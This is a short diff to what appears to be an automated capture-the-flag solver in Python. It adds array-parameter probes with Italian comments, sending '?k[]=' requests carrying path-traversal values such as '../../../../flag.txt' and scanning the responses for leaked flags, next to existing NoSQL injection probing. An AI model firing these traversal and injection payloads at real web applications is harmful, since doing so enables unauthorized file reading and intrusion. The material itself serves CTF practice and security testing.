@@ -1694,6 +1694,14 @@ def attack_type_juggle(start, inv, got):
             _scan_resp(grab, bb, hh, f"nosql {key}")
             if got:
                 return got
+        # parametro-ARRAY: ?k[]=..  (il backend lo tratta male -> errore che LEAKA,
+        # oppure passa un path). Classe array-param (es. ?richiesta[]=, ?id[]=../flag.txt).
+        for av in ("x", "../flag.txt", "../../../../flag.txt", "/flag.txt"):
+            u = bu + "?" + urllib.parse.urlencode({k + "[]": av})
+            _, hh, bb, _ = http(u, note=f"array-param {k}[]={av[:16]}")
+            _scan_resp(grab, bb, hh, f"array {k}[]")
+            if got:
+                return got
     return got
 
 
